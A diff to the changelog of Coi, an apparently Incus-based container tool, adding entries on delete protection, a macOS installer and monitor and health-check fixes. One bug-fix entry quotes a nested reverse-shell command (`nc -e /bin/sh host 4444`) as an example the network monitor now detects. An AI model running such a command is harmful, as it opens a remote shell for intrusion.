@@ -2,13 +2,15 @@
 
 ## Unreleased
 
-### Breaking
-
-- [Breaking] **`[monitoring] audit_log_retention_days` now prunes the audit log (#1285)** — entries older than N days (default 30) are removed from `~/.coi/audit/*.jsonl` when the container's monitor starts and once a day after that; `coi clean` prunes the logs no live monitor holds (a running container's monitor locks its own log and prunes it itself). `0` keeps every entry (pruning off); unset inherits the default. Before, the key was accepted but ignored and the logs grew forever: a monitored container wrote a snapshot every poll. A record without a parseable `timestamp` is never removed.
-
 ### Features
 
+- [Feature] **`[container] delete_protection` keeps persistent containers from deletion (#1294)** — a container launched with it gets Incus' `security.protection.delete` and coi's `user.coi.delete_protection`: `coi kill` and `coi shutdown` stop it and keep it, `coi clean` and `coi clean --pools` skip it, `coi container delete` refuses it, and `incus delete` fails. It implies `persistent` when `persistent` is unset; an explicit `persistent = false` with it is refused. `coi container protect <name>` / `coi container unprotect <name>` set and clear it on an existing container; `coi list` marks protected ones.
 - [Feature] **`install-macos.sh` installs Coi on a Mac in one command (#1267)** — it installs Lima with Homebrew when missing, creates a Lima VM named `coi` (Ubuntu 24.04, `vz`, a quarter of the Mac's memory, your home folder shared read-write at the same path), runs `install.sh` inside it, builds the image, and installs a `coi` command on the Mac that runs Coi in the VM from the current folder. The `coi` command passes the Mac's environment to Coi in the VM (Lima `--preserve-env`) and refuses folders the VM cannot see. The installer lists the plan and waits for RETURN (`--yes` skips this), shows each step with a spinner and the step's latest output line, and keeps the full output in `~/Library/Logs/coi-install-macos.log`. It does not start with less than 15 GiB free (`COI_SKIP_DISK_CHECK=1` skips that check), and stops any step when the Mac drops below 2 GiB free, before the VM's disk fills up. Every failure says how to go on. `COI_VM_SHARE` shares a narrower folder than your home, `COI_VM_CPUS`, `COI_VM_MEMORY` and `COI_VM_DISK` size the VM, and `COI_VERSION` picks the release. `install-macos.sh status` and `install-macos.sh uninstall` show and remove the setup; running it again updates Coi in the VM. On macOS, `install.sh` now points to it.
+
+### Breaking
+
+- [Breaking] **`coi shell --background` refuses an environment variable name that is not a shell name** — a name like `MY-VAR` in `forward_env`, `[defaults.environment]` or `env_commands` started the session and passed the name to tmux; the launch now fails with `invalid environment variable name` before the tool or its tmux session starts, the way an attached `coi shell` already did. Rename the variable to letters, digits and `_`, not starting with a digit.
+- [Breaking] **`[monitoring] audit_log_retention_days` now prunes the audit log (#1285)** — entries older than N days (default 30) are removed from `~/.coi/audit/*.jsonl` when the container's monitor starts and once a day after that; `coi clean` prunes the logs no live monitor holds (a running container's monitor locks its own log and prunes it itself). `0` keeps every entry (pruning off); unset inherits the default. Before, the key was accepted but ignored and the logs grew forever: a monitored container wrote a snapshot every poll. A record without a parseable `timestamp` is never removed.
 
 ### Changed
 
@@ -17,6 +19,12 @@
 ### Bug Fixes
 
 - [Bug Fix] **`coi health` in a Lima VM on a Mac reports the Mac's free disk space (#1267)** — it reported the VM's sparse disk, e.g. 50 GB available with 8 GB free on the Mac. The Mac's `coi` command (`install-macos.sh`) passes the Mac's free space in `COI_HOST_DISK_FREE_KIB`. Disk space is then the smaller of the two, and a storage pool with more free space than the host notes the host's limit and is rated by it. Without that value, a Lima VM's disk space line says that the host's free space is the real limit. The OS line says `[lima]` or `[colima]`, not always `[colima]`.
+- [Bug Fix] **The network monitor reads the sockets of a network namespace no thread is in** — a process can open a socket in a new network namespace and return to the container's own with `setns()`; the socket keeps that namespace alive and is now checked like any other. The monitor finds such sockets with one `incus exec` per poll that runs the container's `python3` (the image has it); without it, those sockets stay unchecked.
+- [Bug Fix] **Container environment values coi sets stay off the host `incus` command line** — the tool's environment, a declared tool's `[env]` and the locked git identity go to Incus in one `incus config edit` read from stdin, not as `incus config set` arguments.
+- [Bug Fix] **A reverse shell in a quoted nested shell payload is detected** — the monitor read the payload of a shell run inside another shell's `-c` code (`bash -c "sh -c 'nc -e /bin/sh host 4444'"`) with its quotes, so it missed a quoted `nc -e` and read a benign `ruby -E UTF-8 s.rb tcp` as a `ruby -e` one-liner. It now removes the payload's quotes as the shell does.
+- [Bug Fix] **The kernel version check reads Debian and Raspberry Pi OS kernels** — a release with a `+` suffix (`6.12.38+deb13-amd64`, `6.12.25+rpt-rpi-v8`) failed to parse, so `coi health` reported "Could not parse kernel version" and the startup check for kernels older than 5.15 was skipped.
+- [Bug Fix] **The image's Docker socket group follows `CODE_USER` (#1271)** — `build.sh` wrote `"group": "code"` to `/etc/docker/daemon.json` and `SocketGroup=code` to the `docker.socket` drop-in, so a build script that changes `CODE_USER` left the socket owned by a group the user is not in.
+- [Bug Fix] **`coi health` reads storage pool sizes given in PiB** — `incus storage info` prints a pool of 1 PiB or more as e.g. `1.50PiB`, which the check took as 1.5 GiB, so the pool's usage and free space were wrong.
 
 ## 0.19.0 (2026-12-10)
 
